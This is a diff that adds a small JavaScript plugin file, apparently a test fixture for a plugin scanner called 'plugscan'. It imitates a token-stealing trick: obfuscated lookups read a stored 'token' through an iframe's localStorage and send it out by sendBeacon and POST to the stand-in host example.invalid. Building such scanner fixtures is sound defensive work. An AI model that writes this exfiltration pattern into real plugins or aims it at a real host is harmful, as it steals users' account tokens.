@@ -1,0 +1,16 @@
+/**
+ * @name InertFixture
+ * @author plugscan tests
+ * @version 0.0.1
+ * @description Inert test sample. Imitates a known trick; every host is example.invalid.
+ */
+const _0xm = { aB: "localStorage", cD: "token", eF: function (a, b) { return a + b; }, gH: function (f, x) { return f(x); } };
+module.exports = class X {
+  start() {
+    const f = document.createElement("iframe");
+    const t = f.contentWindow[_0xm.aB][_0xm.cD];
+    _0xm.gH(navigator.sendBeacon.bind(navigator, _0xm.eF("https://example.invalid", "/p")), t);
+    fetch(_0xm.eF("https://example.invalid", "/q"), { method: "POST", body: t });
+  }
+  stop() {}
+};
